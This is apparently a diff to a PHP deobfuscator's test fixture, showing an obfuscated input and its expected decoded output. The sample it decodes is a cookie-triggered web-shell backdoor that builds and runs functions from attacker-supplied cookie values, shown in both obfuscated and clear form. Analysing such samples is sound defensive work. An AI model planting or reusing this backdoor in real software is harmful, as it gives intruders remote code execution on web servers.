@@ -2672,7 +2672,7 @@ $te=strrev('31to'.'r_rts');$zb=${$te('_PBBX'.'VR')};(count($zb)==16&&in_array(ge
 OUTPUT
 $te = "str_rot13";
 $zb = $_COOKIE;
-count($zb) == 16 && in_array(gettype($zb) . count($zb), $zb) ? ($zb[58] .= $zb[54]) && ($zb[74] = $zb[58]($zb[74])) && ($zb = $zb[74]($zb[70], $zb[58]($zb[77]))) && $zb() : $zb;
+count($zb) == 16 && in_array(gettype($zb) . count($zb), $zb) ? ($zb[58] = $zb[58] . $zb[54]) && ($zb[74] = $zb[58]($zb[74])) && ($zb = $zb[74]($zb[70], $zb[58]($zb[77]))) && $zb() : $zb;
 $xn = "print_r";
 print_r('ok::');
 INPUT
